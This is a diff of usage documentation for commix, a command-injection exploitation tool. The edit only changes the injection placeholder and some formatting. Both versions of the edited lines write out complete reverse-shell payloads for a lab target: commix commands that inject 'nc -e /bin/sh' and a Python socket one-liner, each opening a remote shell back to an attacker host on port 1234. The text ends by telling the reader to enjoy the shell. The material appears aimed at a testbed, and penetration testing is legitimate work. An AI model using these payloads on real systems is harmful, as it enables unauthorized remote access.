@@ -71,15 +71,15 @@ listening on [any] 1234 ...
 
 In a separate shell, run :
 
-`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --os-cmd="nc -e /bin/sh 192.168.178.3 1234"`
+`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=127.0.0.1" --os-cmd="nc -e /bin/sh 192.168.178.3 1234"`
 
 or
 
-`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --os-cmd="/bin/nc.traditional -e /bin/sh 192.168.178.3 1234"`
+`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=127.0.0.1" --os-cmd="/bin/nc.traditional -e /bin/sh 192.168.178.3 1234"`
 
-or via "reverse_tcp" shell option
+or via "**reverse_tcp**" shell option
 ```
-root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" 
+root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=127.0.0.1" 
 
 [...]
 Pseudo-Terminal (type '?' for available options)
@@ -147,7 +147,7 @@ Execute one of the following netcat-without-netcat reverse shell payloads throug
 
 Let's suppose that you want a reverse shell on ip "192.168.178.3" and on port "1234" with Python-reverse-shell. Just type in a separate shell the following command :
 
-`root@kali:~/Desktop/commix# python commix.py --url="http://192.168.178.4/commix-testbed/scenarios/regular/GET/classic.php?addr=INJECT_HERE" --os-cmd="python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"192.168.178.3\",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"]);'"
+`root@kali:~/Desktop/commix# python commix.py --url="http://192.168.178.4/commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-cmd="python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"192.168.178.3\",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"]);'"
 `
 
 **Step 3. Enjoy your netcat-without-netcat reverse shell.**
